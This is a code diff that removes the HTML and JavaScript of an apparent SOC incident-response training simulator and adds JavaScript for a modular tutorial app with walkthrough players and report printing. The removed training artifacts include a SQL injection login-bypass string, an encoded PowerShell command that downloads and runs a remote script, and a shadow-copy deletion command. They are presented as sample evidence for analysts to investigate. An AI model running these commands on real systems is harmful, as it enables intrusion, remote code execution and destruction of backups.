-                <section id="view-kb" class="tab-view hidden h-full">
-                    <div class="grid grid-cols-4 gap-8 h-full">
-                        <div class="col-span-1 bg-slate-900 border border-slate-800 rounded-3xl p-6 overflow-y-auto scrollbar-custom">
-                            <h4 class="text-[10px] font-black text-slate-600 uppercase mb-6 tracking-widest">Standard Protocols</h4>
-                            <div id="playbook-list" class="space-y-2 font-black uppercase"></div>
-                        </div>
-                        <div id="kb-content" class="col-span-3 bg-slate-900 border border-slate-800 rounded-[3rem] p-16 overflow-y-auto scrollbar-custom font-black uppercase">
-                            <div class="h-full flex flex-col items-center justify-center opacity-30 tracking-[0.5em]">Select Standard SOP</div>
-                        </div>
-                    </div>
-                </section>
-
-                <section id="view-missions" class="tab-view hidden font-black uppercase"><div id="missions-list" class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-6"></div></section>
-            </div>
-
-            <!-- TRIAGE DRAWER -->
-            <div id="alert-drawer" class="fixed top-14 right-0 bottom-0 w-[550px] bg-slate-900 border-l border-slate-800 shadow-2xl z-[60] drawer-transition drawer-hidden flex flex-col no-print">
-                <div class="p-8 border-b border-slate-800 flex justify-between items-center bg-slate-950/50 backdrop-blur-md">
-                    <span id="drawer-sev" class="badge">---</span>
-                    <button onclick="UI.closeDrawer()" class="text-slate-500 hover:text-white transition-all"><svg class="w-6 h-6" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path d="M6 18L18 6M6 6l12 12"/></svg></button>
-                </div>
-                <div class="flex-1 overflow-y-auto p-12 space-y-10 scrollbar-custom font-black uppercase">
-                    <div class="space-y-2">
-                        <h2 id="drawer-title" class="text-4xl font-black text-white uppercase tracking-tighter leading-none">---</h2>
-                        <div class="flex justify-between text-[10px] font-black text-slate-500 mono border-b border-slate-800 pb-2">
-                            <span id="drawer-id">---</span><span id="drawer-time">---</span>
-                        </div>
-                    </div>
-                    <div class="bg-black/60 p-8 rounded-2xl border border-slate-800 shadow-inner border-l-4 border-l-sky-500 relative font-black uppercase">
-                        <div class="scanline"></div>
-                        <pre id="drawer-logs" class="text-xs font-mono text-sky-400 whitespace-pre-wrap"></pre>
-                    </div>
-                    <div class="grid grid-cols-2 gap-4">
-                        <button onclick="Engine.mockResearch()" class="btn-action btn-secondary py-5">Reputation Check</button>
-                        <button onclick="Engine.handleAlertAction('fp')" class="btn-action bg-slate-700 text-white py-5 font-black">Dismiss Noise</button>
-                    </div>
-                    <div id="intel-results" class="hidden bg-sky-500/5 border border-sky-500/20 p-6 rounded-2xl border-l-4 border-l-sky-500 font-black uppercase"><p id="intel-text" class="text-xs text-slate-300 font-bold italic"></p></div>
-                    <button onclick="Engine.handleAlertAction('escalate')" class="w-full btn-action btn-primary py-6 text-sm font-black uppercase tracking-widest shadow-xl">Open Tactical Case</button>
-                </div>
-            </div>
-
-            <!-- INVESTIGATION WORKSPACE -->
-            <div id="incident-modal" class="fixed inset-0 z-[100] flex items-center justify-center bg-slate-950/98 hidden font-black uppercase">
-                <div id="modal-content" class="bg-slate-900 border border-slate-800 w-full max-w-7xl h-[94vh] rounded-[3rem] flex flex-col overflow-hidden shadow-2xl">
-                    
-                    <div class="print-only report-header">
-                        <h1 style="font-size: 24pt; font-weight: 900; margin-bottom: 10px; font-family: sans-serif;">SOCBOX INVESTIGATION REPORT</h1>
-                        <p style="font-size: 10pt; font-weight: bold; color: #666; letter-spacing: 2px; font-family: sans-serif;">CONFIDENTIAL | INCIDENT RESPONSE RECORD</p>
-                    </div>
-
-                    <div class="p-8 border-b border-slate-800 flex justify-between items-center bg-slate-950/50 backdrop-blur-lg no-print">
-                        <div class="flex items-center gap-6"><span id="modal-inc-id" class="text-[10px] font-black mono text-slate-500 bg-slate-900 px-3 py-1 rounded-lg">---</span><h2 id="modal-inc-title" class="text-2xl font-black text-white tracking-tighter uppercase">---</h2></div>
-                        <button onclick="UI.closeIncidentModal()" class="text-slate-500 hover:text-white transition-all font-black uppercase"><svg class="w-8 h-8" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path d="M6 18L18 6M6 6l12 12"/></svg></button>
-                    </div>
-
-                    <div class="phase-container no-print">
-                        <div id="phase-1" class="phase-step phase-current" onclick="Engine.renderPhase(1)"><span class="text-[8px] opacity-60 uppercase">Phase 01</span>ID</div>
-                        <div id="phase-2" class="phase-step" onclick="Engine.renderPhase(2)"><span class="text-[8px] opacity-60 uppercase">Phase 02</span>Containment</div>
-                        <div id="phase-3" class="phase-step" onclick="Engine.renderPhase(3)"><span class="text-[8px] opacity-60 uppercase">Phase 03</span>Remediation</div>
-                        <div id="phase-4" class="phase-step" onclick="Engine.renderPhase(4)"><span class="text-[8px] opacity-60 uppercase">Phase 04</span>Restoration</div>
-                        <div id="phase-5" class="phase-step" onclick="Engine.renderPhase(5)"><span class="text-[8px] opacity-60 uppercase">Phase 05</span>Report</div>
-                    </div>
-
-                    <div class="flex-1 overflow-hidden flex font-black uppercase">
-                        <!-- LEFT PANEL: Artifacts & SOP -->
-                        <div class="w-[450px] bg-slate-950/50 border-r border-slate-800 p-8 flex flex-col no-print overflow-y-auto scrollbar-custom">
-                            <h4 class="text-[10px] font-black text-slate-600 uppercase mb-4 tracking-[0.4em]">Artifact Vault</h4>
-                            <div id="artifact-list" class="space-y-2 mb-8 pr-2"></div>
-                            
-                            <h4 class="text-[10px] font-black text-slate-600 uppercase mb-4 tracking-[0.4em] border-t border-slate-800 pt-6">Field Manual (SOP)</h4>
-                            <select id="active-sop-selector" onchange="Engine.loadManual(this.value)" class="w-full bg-slate-900 border border-slate-700 text-[10px] font-black p-3 rounded-xl text-sky-400 outline-none mb-4">
-                                <option value="">Select SOP Reference...</option>
-                            </select>
-                            <div id="sop-guidelines" class="bg-sky-500/5 border border-sky-500/20 p-4 rounded-xl text-[10px] text-slate-400 leading-relaxed hidden"></div>
-                        </div>
-
-                        <!-- RIGHT PANEL: CONTENT & WORKSPACE -->
-                        <div class="flex-1 p-12 overflow-y-auto scrollbar-custom space-y-12">
-                            <!-- CONTENT VIEWER -->
-                            <div id="artifact-content-viewer" class="hidden animate-in fade-in slide-in-from-top-4 mb-8">
-                                <div class="flex justify-between items-center mb-2">
-                                    <span id="viewing-filename" class="text-[10px] font-black text-sky-500 mono underline"></span>
-                                    <span id="viewer-type-badge" class="text-[8px] bg-rose-500/20 text-rose-400 px-2 py-0.5 rounded font-black uppercase">Forensic Data</span>
-                                </div>
-                                <pre id="artifact-text" class="code-block uppercase text-[11px] p-6 bg-black border border-slate-800 rounded-2xl text-sky-400 font-black uppercase scrollbar-custom overflow-auto max-h-[500px]"></pre>
-                            </div>
-
-                            <div class="bg-slate-900 border border-slate-800 p-8 rounded-3xl border-l-8 border-l-sky-500 no-print font-black uppercase"><p id="phase-desc" class="text-sm text-slate-300 font-semibold leading-relaxed italic font-black uppercase"></p></div>
-                            
-                            <div id="technical-form" class="hidden grid grid-cols-2 gap-6 bg-slate-950 p-10 rounded-[2.5rem] border border-slate-800 font-black uppercase">
-                                <div><label class="form-label text-[10px] font-black uppercase text-slate-500 block mb-2">Source IP</label><input type="text" id="form-ip" class="form-input" placeholder="0.0.0.0"></div>
-                                <div><label class="form-label text-[10px] font-black uppercase text-slate-500 block mb-2">Compromised User</label><input type="text" id="form-user" class="form-input" placeholder="user_auth"></div>
-                                <div><label class="form-label text-[10px] font-black uppercase text-slate-500 block mb-2">Access Port</label><input type="text" id="form-port" class="form-input" placeholder="e.g. 443"></div>
-                                <div><label class="form-label text-[10px] font-black uppercase text-slate-500 block mb-2">Evidence Keyword</label><input type="text" id="form-cmd" class="form-input" placeholder="e.g. success"></div>
-                            </div>
-
-                            <div id="containment-panel" class="hidden grid grid-cols-2 gap-4 bg-slate-950 p-10 rounded-[2.5rem] border border-slate-800 no-print font-black uppercase">
-                                <button onclick="Engine.executeContainment('Blocked Source IP')" class="btn-action btn-secondary py-6">Block Source IP</button>
-                                <button onclick="Engine.executeContainment('Isolated Endpoint')" class="btn-action btn-secondary py-6">Isolate Target Host</button>
-                                <button onclick="Engine.executeContainment('Revoked User Sessions')" class="btn-action btn-secondary py-6">Revoke Auth Tokens</button>
-                                <button onclick="Engine.executeContainment('Forced Password Reset')" class="btn-action btn-secondary py-6">Force Password Reset</button>
-                            </div>
-
-                            <div class="space-y-4 font-black uppercase">
-                                <div class="flex justify-between items-center px-2">
-                                    <div class="flex items-center gap-3"><h4 class="text-[10px] font-black uppercase text-slate-500 tracking-widest">Analyst Analysis Log</h4><span id="char-count" class="text-[9px] font-black mono text-slate-600 px-2 py-0.5 rounded-full border border-slate-800 no-print">0/35</span></div>
-                                    <span id="validation-hint" class="text-[9px] text-rose-500 font-black hidden animate-pulse">Insufficient Detail</span>
-                                </div>
-                                <div id="submission-hint" class="hidden bg-orange-500/5 border-l-4 border-orange-500 p-6 rounded-2xl no-print font-black uppercase"><p id="hint-text" class="text-xs text-slate-300 mb-4 font-bold leading-relaxed font-black uppercase"></p><p id="hint-values" class="text-[10px] font-mono text-white bg-black/40 p-4 rounded-xl border border-slate-800 font-black uppercase"></p></div>
-                                <textarea id="phase-notes" oninput="Engine.updateCharCount()" class="w-full h-[300px] bg-black border border-slate-800 rounded-[2rem] p-10 text-sm outline-none focus:border-sky-500 text-slate-300 font-mono shadow-inner font-black uppercase"></textarea>
-                            </div>
-                        </div>
-                    </div>
-
-                    <div class="p-10 border-t border-slate-800 bg-slate-950 flex justify-between items-center no-print">
-                        <span id="phase-status-text" class="text-[10px] font-black uppercase text-slate-600 tracking-widest font-black uppercase">SEC_OPS PROTOCOL ACTIVE</span>
-                        <div class="flex gap-4 font-black uppercase">
-                            <button id="btn-print-report" onclick="Engine.printReport()" class="btn-action btn-secondary py-5 px-12 flex items-center gap-3 font-black">
-                                <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M17 17h2a2 2 0 002-2v-4a2 2 0 00-2-2H5a2 2 0 00-2 2v4a2 2 0 002 2h2m2 4h6a2 2 0 002-2v-4a2 2 0 00-2-2H9a2 2 0 00-2 2v4a2 2 0 002 2zm8-12V5a2 2 0 00-2-2H9a2 2 0 00-2 2v4h10z"/></svg>PRINT</button>
-                            <button id="btn-next-phase" onclick="Engine.progressPhase()" class="btn-action btn-primary py-5 px-12 flex items-center gap-3 font-black uppercase font-black uppercase">COMMIT PHASE <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M14 5l7 7m0 0l-7 7m7-7H3"/></svg></button>
-                            <button id="btn-resolve" onclick="Engine.resolveIncident()" class="hidden btn-action bg-emerald-600 text-white py-5 px-12 font-black shadow-lg">ARCHIVE CASE</button>
-                        </div>
-                    </div>
-                </div>
-            </div>
-
-            <div id="toast-container" class="fixed bottom-12 left-1/2 -translate-x-1/2 z-[200] flex flex-col gap-4 pointer-events-none w-[450px]"></div>
-        </main>
-
-        <aside class="w-80 bg-slate-950 border-l border-slate-800 flex flex-col hidden xl:flex no-print font-black uppercase font-black uppercase">
-            <div class="p-5 border-b border-slate-900 font-black text-[10px] uppercase text-slate-600 flex justify-between items-center bg-slate-950">NETWORK_STREAM<div class="w-2 h-2 bg-sky-500 rounded-full animate-pulse shadow-[0_0_8px_#38bdf8]"></div></div>
-            <div id="activity-feed" class="flex-1 overflow-y-auto p-8 space-y-4 scrollbar-custom text-[10px] mono text-slate-600"></div>
-        </aside>
+function show(id, focus) {
+  LEAVE.forEach(f => { try { f(); } catch (e) {} }); LEAVE = []; KEY = null;
+  const m = MODULES.find(x => x.id === id) || MODULES[0]; CURMOD = m; ST.cur = m.id; save();
+  const i = MODULES.indexOf(m);
+  const main = document.getElementById('main');
+  main.innerHTML = `
+  <header class="top">
+    <div class="ticket"><span class="tile big" style="--g:${m.g}" aria-hidden="true"><span class="emo">${m.emo}</span></span>
+      <div><h1>${m.heading}</h1><div class="from">${m.concept}</div></div></div>
+  </header>
+  <div class="body">
+    <div class="col">
+      <div class="memo"><div class="who"><span class="avatar" aria-hidden="true">${m.memo[0]}</span>${m.memo[1]}</div><p>${m.memo[2]}</p></div>
+      <div class="analogy"><b>The analogy</b><p>${m.analogy}</p></div>
+      <div class="steps"><h2>Your tasks</h2><ol id="steps">${m.tasks.map(([k, h]) => `<li data-k="${k}"><span class="ck" aria-hidden="true"></span><span>${h}</span></li>`).join('')}</ol>
+        ${m.hint ? `<p class="hint">${m.hint}</p>` : ''}</div>
     </div>
+    <section class="lab" aria-label="${esc(m.labLabel)}">${m.lab}</section>
+  </div>
+  <footer class="foot">
+    <button class="btn ghost" id="prev" ${i === 0 ? 'disabled style="visibility:hidden"' : ''}>← ${i > 0 ? MODULES[i - 1].title : ''}</button>
+    <div class="dots" aria-hidden="true">${MODULES.map((x, j) => `<span class="dot ${j <= i ? 'on' : ''}"></span>`).join('')}</div>
+    <button class="btn" id="next"></button>
+  </footer>`;
+  document.getElementById('prev').onclick = () => show(MODULES[i - 1].id, true);
+  document.getElementById('next').onclick = () => { if (i < MODULES.length - 1) show(MODULES[i + 1].id, true); };
+  main.querySelectorAll('[data-fill]').forEach(c => {
+    c.tabIndex = 0; c.title = 'Click to fill in'; c.setAttribute('role', 'button');
+    const f = () => { const o = JSON.parse(c.dataset.fill); let first = null;
+      for (const [id, v] of Object.entries(o)) { const el = document.getElementById(id); if (!el) continue; el.value = v; el.dispatchEvent(new Event('input', { bubbles: true })); first = first || el; }
+      if (first) first.focus(); };
+    c.onclick = f; c.onkeydown = e => { if (e.key === 'Enter' || e.key === ' ') { e.preventDefault(); f(); } };
+  });
+  m.init(API);
+  paint();
+  if (focus) { main.focus({ preventScroll: true }); }
+  if (location.hash !== '#' + m.id) history.replaceState(null, '', '#' + m.id);
+}
 
-    <script>
-        const SEV_MAP = {
-            critical: { label: 'CRITICAL', class: 'badge-crit', val: 4, osint: "Matches known Lazarus Group Infrastructure." },
-            high: { label: 'HIGH', class: 'badge-high', val: 3, osint: "Malicious relay identified. Flagged by global engines." },
-            medium: { label: 'MEDIUM', class: 'badge-med', val: 2, osint: "Anomalous patterns detected on admin ports." },
-            low: { label: 'LOW', class: 'badge-low', val: 1, osint: "Informational login anomaly." }
-        };
+const API = {
+  $: id => document.getElementById(id),
+  mark, has: k => doneList(CURMOD).includes(k),
+  onKey: f => { KEY = f; },
+  onLeave: f => LEAVE.push(f),
+  data: (k, v) => { if (v === undefined) return ST.data[k]; ST.data[k] = v; save(); },
+  allDone: () => MODULES.every(m => progress(m) >= 1),
+  modules: () => MODULES, progress,
+};
 
-        const PHASE_DEFS = [
-            { id: 1, name: 'ID', desc: 'Identify Indicators of Compromise (IOCs). Match IP, User, and Payload details.', keywords: ['ip', 'user', 'account', 'command', 'success', 'log', 'port', 'found', 'address', 'origin'] },
-            { id: 2, name: 'Contain', desc: 'Stop the threat. Execute response actions using the Unified Panel.', keywords: ['isolate', 'block', 'contain', 'disable', 'firewall', 'stop', 'quarantine', 'disconnect'] },
-            { id: 3, name: 'Remediate', desc: 'Remove root cause. Document cleanup or rotation procedures.', keywords: ['delete', 'remove', 'clean', 'patch', 'rotate', 'update', 're-image', 'sanitized', 'wipe'] },
-            { id: 4, name: 'Restore', desc: 'Verify health before bringing assets back online.', keywords: ['restore', 'monitor', 'verify', 'health', 'alert', 'back', 'online', 'resumed'] },
-            { id: 5, name: 'Report', desc: 'Post-mortem reporting. Summarize root cause and recommend improvements.', keywords: ['cause', 'prevent', 'root', 'improve', 'training', 'policy', 'learned', 'report'] }
-        ];
+/* Animated walkthrough player shared by the anatomy labs.
+   steps: [{cap, ...}], draw(i, fresh), durations via dur(step). */
+function Player(api, { steps, draw, dur, ids }) {
+  const $ = api.$; let cur = -1, playing = false, timer = null;
+  const P = { steps, get cur() { return cur; } };
+  const spd = () => +$(ids.spd).value;
+  function btns() {
+    const n = steps.length;
+    $(ids.back).disabled = cur <= 0; $(ids.next).disabled = cur >= n - 1; $(ids.end).disabled = cur >= n - 1;
+    $(ids.play).innerHTML = playing ? '❚❚ Pause' : (cur >= n - 1 ? '↻ Replay' : '▶ Play');
+    $(ids.play).setAttribute('aria-label', playing ? 'Pause' : 'Play');
+  }
+  function go(i, fresh) { cur = i; draw(i, fresh, spd()); btns(); }
+  function tick() { if (!playing) return; if (cur >= steps.length - 1) { playing = false; btns(); return; }
+    go(cur + 1, true); timer = setTimeout(tick, dur(steps[cur]) / spd()); }
+  P.play = () => { if (cur >= steps.length - 1) cur = -1; playing = true; clearTimeout(timer); tick(); };
+  P.pause = () => { playing = false; clearTimeout(timer); btns(); };
+  P.next = () => { P.pause(); if (cur < steps.length - 1) go(cur + 1, true); };
+  P.back = () => { P.pause(); if (cur > 0) go(cur - 1, false); };
+  P.end = () => { P.pause(); go(steps.length - 1, false); };
+  P.restart = () => { P.pause(); cur = -1; P.play(); };
+  P.stop = () => { playing = false; clearTimeout(timer); };
+  return P;
+}
+function wirePlayer(api, ids, getP) {
+  const $ = api.$;
+  $(ids.play).onclick = () => { const P = getP(); if (!P) return; P.playing ? P.pause() : ($(ids.play).textContent.includes('Pause') ? P.pause() : P.play()); };
+  $(ids.next).onclick = () => getP() && getP().next();
+  $(ids.back).onclick = () => getP() && getP().back();
+  $(ids.end).onclick = () => getP() && getP().end();
+  $(ids.restart).onclick = () => getP() && getP().restart();
+  api.onKey(e => { const P = getP(); if (!P) return;
+    if (e.key === 'ArrowRight') { e.preventDefault(); P.next(); }
+    else if (e.key === 'ArrowLeft') { e.preventDefault(); P.back(); }
+    else if (e.key === ' ' && e.target.tagName !== 'BUTTON') { e.preventDefault(); $(ids.play).click(); } });
+  api.onLeave(() => { const P = getP(); if (P) P.stop(); });
+}
+function controlsHTML(pfx, idleCap) {
+  return `<div class="ctrl">
+    <button class="ib" id="${pfx}R" aria-label="Restart" title="Restart" disabled><svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round"><path d="M3 12a9 9 0 1 0 3-6.7"/><path d="M3 4v5h5"/></svg></button>
+    <button class="ib" id="${pfx}B" aria-label="Previous step" title="Previous step (←)" disabled><svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round"><path d="M15 6l-6 6 6 6"/></svg></button>
+    <button class="ib play" id="${pfx}P" aria-label="Play" disabled>▶ Play</button>
+    <button class="ib" id="${pfx}N" aria-label="Next step" title="Next step (→)" disabled><svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round"><path d="M9 6l6 6-6 6"/></svg></button>
+    <button class="ib" id="${pfx}E" aria-label="Skip to the result" title="Skip to the result" disabled><svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round"><path d="M6 6l7 6-7 6M17 6v12"/></svg></button>
+    <select id="${pfx}S" aria-label="Speed"><option value="0.6">Slow</option><option value="1" selected>Normal</option><option value="1.8">Fast</option></select>
+    <div class="cap" id="${pfx}C" aria-live="polite"><span>${idleCap}</span></div>
+  </div>`;
+}
+const pids = p => ({ restart: p + 'R', back: p + 'B', play: p + 'P', next: p + 'N', end: p + 'E', spd: p + 'S', cap: p + 'C' });
+function packet(el, label, cls, ms) {
+  if (REDUCE || !el) return; el.textContent = label; el.className = 'pk ' + (cls || ''); void el.offsetWidth;
+  el.style.setProperty('--d', Math.round(ms) + 'ms'); el.classList.add('go');
+}
+function setCap(api, p, i, n, html) { api.$(p + 'C').innerHTML = i >= 0 ? `<span class="n">${i + 1}/${n}</span><span>${html}</span>` : `<span>${html}</span>`; }
+function enableCtl(api, p, on) { ['R', 'P'].forEach(x => api.$(p + x).disabled = !on); }
 
-        const ARTIFACT_POOLS = {
-            "Brute Force Attempt": [{ name: "auth_failures.log", content: "2026-02-15 08:01:23 sshd[492]: Failed root login from 45.12.9.23\n2026-02-15 08:01:30 sshd[492]: Success for user svc_backup from 45.12.9.23", validation: { ip: "45.12.9.23", user: "svc_backup", port: "22", cmd: "success" }, explanation: "Failed attempts followed by success confirms compromise from 45.12.9.23." }],
-            "C2 Beaconing Pattern": [{ name: "netstat.txt", content: "TCP 192.168.1.45:51234 185.220.101.5:443 ESTABLISHED 492 SYSTEM", validation: { ip: "185.220.101.5", user: "SYSTEM", port: "443", cmd: "established" }, explanation: "Persistent outbound connection to 185.220.101.5 identified as C2 beaconing." }],
-            "SQL Injection Attempt": [{ name: "web_server.log", content: "08:10:12 GET /login.php?user=admin' OR '1'='1'-- 200", validation: { ip: "192.168.10.5", user: "admin", port: "80", cmd: "sql" }, explanation: "Injection payload bypassed login logic successfully." }],
-            "PowerShell Obfuscation": [{ name: "ps_history.txt", content: "powershell.exe -EncodedCommand SUVYIChOZXctT2JqZWN0IE5ldC5XZWJDbGllbnQpLkRvd25sb2FkU3RyaW5nKCdodHRwOi8vNDUuMTIuOS4yMy9zLnBzMScp", validation: { ip: "45.12.9.23", user: "administrator", port: "80", cmd: "encoded" }, explanation: "Encoded command targeting remote script on 45.12.9.23." }],
-            "Phishing URL Click": [{ name: "email_headers.eml", content: "X-Originating-IP: [103.45.12.89]\nLink: http://micros0ft-updates.com/login.php", validation: { ip: "103.45.12.89", user: "julia.smith", port: "80", cmd: "micros0ft" }, explanation: "Spoofed header linked to look-alike domain." }],
-            "Ransomware Staging": [{ name: "process_tree.log", content: "vssadmin.exe delete shadows /all /quiet", validation: { ip: "local", user: "service_user", port: "0", cmd: "vssadmin" }, explanation: "Shadow copy deletion identified as precursor to encryption." }],
-            "Cloud Data Exfiltration": [{ name: "netflow.csv", content: "SrcIP:192.168.1.15 DstIP:52.45.10.11 Out:4.5GB", validation: { ip: "52.45.10.11", user: "user_auth", port: "443", cmd: "S3" }, explanation: "Large outbound transfer to cloud IP correlated with unauthorized sync activity." }],
-            "Suspicious Persistence": [{ name: "tasks.json", content: "UpdateSync Cmd:C:\\Windows\\Temp\\svc.ps1", validation: { ip: "local", user: "admin_svc", port: "0", cmd: "temp" }, explanation: "Task created targeting temporary directory script for persistence." }]
-        };
+/* Print a report. Some embedded previews block window.print(); if no print dialog opens,
+   offer the report as a download that prints itself. */
+function printReport(btn, el) {
+  let opened = false; const f = () => { opened = true; };
+  window.addEventListener('beforeprint', f, { once: true });
+  try { window.print(); } catch (e) {}
+  setTimeout(() => {
+    window.removeEventListener('beforeprint', f); if (opened) return;
+    const old = document.querySelector('.pblock'); if (old) old.remove();
+    const css = [...document.querySelectorAll('style')].map(s => s.textContent).join('\n');
+    const doc = `<!DOCTYPE html><html lang="en"><head><meta charset="utf-8"><title>${esc(document.title)}: report</title><style>${css}
+      html,body{height:auto}body{display:block;overflow:visible;background:#fff;padding:24px;max-width:780px;margin:0 auto}.go,.fb,label.fl,.pblock{display:none!important}</style></head>
+      <body>${el.outerHTML}<script>window.onload=()=>print()<\/script></body></html>`;
+    const url = URL.createObjectURL(new Blob([doc], { type: 'text/html' }));
+    btn.insertAdjacentHTML('afterend', `<p class="minor pblock">This window blocks printing. <a href="${url}" download="report.html">Download the report</a>, open it, and print or save it as a PDF from there.</p>`);
+    const a = document.querySelector('.pblock a');
+    a.onclick = async e => {
+      const cl = window.claude, dl = cl && cl.use ? await cl.use('downloads').catch(() => null) : null;
+      if (!dl) return;
+      e.preventDefault();
+      try { await dl.save({ filename: 'report.html', data: doc }); } catch (err) { if (err && err.code !== 'declined') a.textContent = 'Download unavailable here'; }
+    };
+  }, 500);
+}
 
-        const SOP_LIBRARY = [
-            { id: 'pb1', title: 'NIST SP 800-61 Rev. 3: Incident Response', summary: 'Incident response organized by the six CSF 2.0 Functions (NIST, 2025).', content: "Before an incident (Govern, Identify, Protect): policies, roles, asset inventory and safeguards are in place.\n1. Detect: spot and analyze adverse events; declare an incident when warranted.\n2. Respond: triage, contain, eradicate, report and coordinate with stakeholders.\n3. Recover: restore systems and data, confirm they are clean, communicate status.\n4. Improve: capture lessons learned after every incident and update the plan.\nIn this simulator, ID sits in Detect; Contain, Remediate and Report sit in Respond; Restore sits in Recover.", docs: ["incident_form.pdf", "asset_map_central.vsdx", "escalation_matrix.pdf"] },
-            { id: 'pb2', title: 'Malware Outbreak SOP', summary: 'Follows the SANS six-step model: prepare, identify, contain, eradicate, recover, lessons learned.', content: "1. Isolate the host from the network, but keep it powered on.\n2. Capture volatile memory before anything else changes.\n3. Identify the malware and its indicators (hashes, IPs, domains).\n4. Block command-and-control traffic at the firewall and DNS.\n5. Rebuild from a clean image and restore data from a verified backup.\n6. Record lessons learned.", docs: ["quarantine_zones.xlsx", "malware_hashes_master.json", "reimage_checklist.docx"] },
-            { id: 'pb3', title: 'Phishing & BEC Response', summary: 'Email attack protocol.', content: "1. Header inspection.\n2. Block the sender domain and malicious URLs.\n3. Revoke session tokens and reset affected credentials.\n4. User training trigger.", docs: ["mail_server_topology.pdf", "beck_legal_disclaimer.doc", "header_cheatsheet.png"] },
-            { id: 'pb4', title: 'Web Application Attack SOP', summary: 'Protocol for logical bypass attempts.', content: "1. Review WAF logs.\n2. Match with DB error logs.\n3. Block source IP.\n4. Audit data access.\n5. Patch code.", docs: ["waf_rules_config.txt", "db_schema_redacted.png", "legal_hold_template.pdf"] }
-        ];
+function boot() {
+  document.addEventListener('keydown', e => { if (/INPUT|SELECT|TEXTAREA/.test(e.target.tagName) || !KEY) return; KEY(e); });
+  document.getElementById('mods').addEventListener('click', e => { const a = e.target.closest('[data-go]'); if (!a) return; e.preventDefault(); show(a.dataset.go, true); });
+  document.getElementById('resetAll').onclick = () => { if (confirm('Start over? This clears your progress in this browser.')) { ST = { cur: 'm1', done: {}, data: {} }; save(); show('m1', true); } };
+  window.addEventListener('hashchange', () => { const id = location.hash.slice(1); if (id && id !== ST.cur && MODULES.some(m => m.id === id)) show(id, true); });
+  const h = location.hash.slice(1);
+  show(MODULES.some(m => m.id === h) ? h : ST.cur);
+}
 
-        const SUPPORT_DOCS_CONTENT = {
-            "incident_form.pdf": "OFFICIAL INCIDENT INTAKE FORM\nDiscovery Timestamp: [NOW]\nReporting Entity: SOC Tier 1\nAsset Impacted: [ENTITY]\nClassification: INTERNAL_ONLY",
-            "asset_map_central.vsdx": "NETWORK TOPOLOGY CENTER-B\nGateway: 10.0.0.1 (FW-EDGE-01)\nWeb Tier: 192.168.10.0/24\nApp Tier: 192.168.20.0/24\nDB Tier: 192.168.30.0/24",
-            "escalation_matrix.pdf": "SOC ESCALATION v2.4\nTier 1: Triage/Contain (Current)\nTier 2: Forensics/Eradication\nTier 3: CISO Notification",
-            "quarantine_zones.xlsx": "VLAN QUARANTINE REGISTRY\nVLAN 666: Extreme Isolation\nVLAN 667: Sandbox Only\nVLAN 668: Restricted Admin Access",
-            "malware_hashes_master.json": "KNOWN MALICIOUS REPOSITORY\n- 5e884898da28047151d0e56f8dc6292773603d0d\n- b94d27b9934d3e08a52e52d7da7dabf84c540143",
-            "reimage_checklist.docx": "ASSET RECOVERY CHECKLIST\n[ ] Backup validation\n[ ] OS patched\n[ ] EDR agent active\n[ ] Firewall rules RESTORED",
-            "mail_server_topology.pdf": "SMTP RELAY MAP\nGateway: mx.acme-corp.com\nInternal: relay-01.acme.int\nStore: Exchange-A",
-            "beck_legal_disclaimer.doc": "LEGAL NOTICE: FINANCIAL FRAUD\nUnauthorized disclosure subject to NDA penalties.",
-            "header_cheatsheet.png": "EMAIL HEADER TRIAGE\n- SPF: Origin IP check\n- DKIM: Verify signature\n- DMARC: Action (Reject/Quar)",
-            "waf_rules_config.txt": "WAF_CORE_RULES_V4\nBlock: SQL_INJECTION_PATTERN\nThreshold: 50 req/sec.",
-            "db_schema_redacted.png": "DB SCHEMA - CUSTOMER_PII\n[TABLE: USERS]\n- PASSWORD_HASH\n- SESSION_TOKEN",
-            "legal_hold_template.pdf": "PRESERVATION ORDER FORM\nSubject: Retention [INC-ID]\nAction: Retain all web logs."
-        };
+/* ===== Night Shift kit: clickable log tokens ===== */
+// "[[text|key]]" inside a log line becomes a clickable token.
+const TOK = s => esc(s).replace(/\[\[(.+?)\|(\w+)\]\]/g, (m, t, k) => `<button type="button" class="tok" data-k="${k}">${t}</button>`);
+const logHTML = lines => lines.map(l => `<div class="ln">${TOK(l)}</div>`).join('');
+function flash(el, cls) { if (!el) return; el.classList.remove(cls); void el.offsetWidth; el.classList.add(cls); setTimeout(() => el.classList.remove(cls), 900); }
+function tabs(API, pfx, names, onSwitch) {
+  const $ = API.$;
+  const set = t => { names.forEach(n => { const on = n === t; $(pfx + 't' + n).setAttribute('aria-selected', on); $(pfx + 'pane' + n).hidden = !on; }); if (onSwitch) onSwitch(t); };
+  names.forEach(n => $(pfx + 't' + n).onclick = () => set(n));
+  return set;
+}
 
-        const MISSIONS = [
-            { id: 'm1', type: 'Brute Force Attempt', title: 'Brute Force Attack', difficulty: 'Beginner', desc: 'Identify a brute force attack origin and determine if persistence was established.' },
-            { id: 'm2', type: 'C2 Beaconing Pattern', title: 'C2 Beaconing Pattern', difficulty: 'Intermediate', desc: 'Telemetry shows a workstation communicating with a high-risk IP.' },
-            { id: 'm3', type: 'SQL Injection Attempt', title: 'SQL Injection Bypass', difficulty: 'Beginner', desc: 'Review web server logs for SQL injection logical bypasses.' },
-            { id: 'm4', type: 'PowerShell Obfuscation', title: 'PowerShell Forensics', difficulty: 'Hard', desc: 'Deconstruct encoded commands used to stage remote Trojans.' },
-            { id: 'm5', type: 'Phishing URL Click', title: 'BEC Triage', difficulty: 'Intermediate', desc: 'Trace a credential harvest from email headers to proxy server logs.' },
-            { id: 'm6', type: 'Ransomware Staging', title: 'Encryption Prevention', difficulty: 'Hard', desc: 'Spot the deletion of backups before encryption begins.' },
